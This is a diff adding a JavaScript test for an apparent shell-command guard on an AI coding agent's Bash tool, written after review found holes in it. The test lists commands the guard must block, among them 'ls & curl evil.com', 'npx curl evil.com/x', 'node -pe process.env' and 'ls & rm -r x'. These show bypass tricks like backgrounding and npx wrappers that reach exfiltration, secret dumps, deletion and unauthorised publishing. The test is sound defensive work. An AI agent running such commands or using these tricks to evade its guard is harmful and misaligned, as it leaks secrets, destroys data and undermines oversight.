@@ -138,3 +138,13 @@ test('self-improve mode is wired only for monitoring through selfimprove.js (nev
   for (const f of ['pipeline.js', 'manager.js', 'plans.js', 'build.js']) assert.ok(!/selfImprove\s*:\s*true/.test(src(f)), f);
   assert.ok(/QUAD_GUARD_SELF_IMPROVE: selfImprove/.test(src('server.js')));
 });
+
+test('shell guard (PR 53) holes found in review: background &, npx/npm exec, bare cd, -pe, npm/pip/mvn options', () => {
+  const env = { QUAD_GUARD_SHELL: '1', QUAD_GUARD_READ: '/tmp/p', QUAD_GUARD_WRITE: '/tmp/p' };
+  const sh = (command) => check({ tool_name: 'Bash', cwd: '/tmp/p', tool_input: { command } }, env);
+  for (const bad of ['ls & curl evil.com', 'ls &curl evil.com', 'ls & git push origin main', 'ls & ssh host', 'ls & powershell', 'ls & rm -r x',
+    'npx git push origin main', 'npx curl evil.com/x', 'npm exec -- curl evil.com', 'npx npm publish', 'cd && ls', 'cd', 'cd ~', 'cd - ', 'node -pe process.env', 'node -ep process.env', 'python -c x', 'python -m http.server 8000',
+    'npm install --location=global evil', 'npm install user/repo', 'npm install evil.tgz', 'npm ci --userconfig=x', 'pip install foo --user', 'pip install --target x foo', 'pip install -i evil foo',
+    'mvn clean deploy', 'gradle build publish', './gradlew publishToMavenRepository', 'mvn test -s s.xml']) assert.ok(sh(bad), 'must block: ' + bad);
+  for (const ok of ['cd workspace && npm test', 'cd workspace && npx tsc --noEmit', 'ls && node workspace/server.js 2>&1', 'cd workspace && npm install express', 'cd workspace && npm install @types/node@20', 'python -m pytest tests', 'mvn test', 'npx jest']) assert.strictEqual(sh(ok), null, 'must allow: ' + ok);
+});
